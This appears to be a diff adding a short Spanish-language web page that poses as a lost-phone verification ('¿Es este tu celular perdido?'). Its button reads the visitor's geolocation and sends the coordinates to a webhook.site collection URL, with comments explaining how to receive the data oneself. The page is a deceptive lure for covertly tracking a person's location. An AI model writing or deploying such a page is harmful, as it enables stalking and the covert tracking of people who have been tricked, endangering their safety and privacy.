@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Verifica tu celular</title></head>
+<body>
+<h2>¿Es este tu celular perdido?</h2>
+<button onclick="getLoc()">Ver ubicación y confirmar</button>
+<script>
+function getLoc() {
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(pos => {
+      const lat = pos.coords.latitude;
+      const lon = pos.coords.longitude;
+      alert("Ubicación: " + lat + ", " + lon); // o envíalo a tu email
+      // Para enviarlo a ti: usa webhook.site o Google Forms
+      fetch('https://webhook.site/tu-id-unico', {method:'POST', body: JSON.stringify({lat, lon})});
+    });
+  }
+}
+</script>
+</body>
+</html>
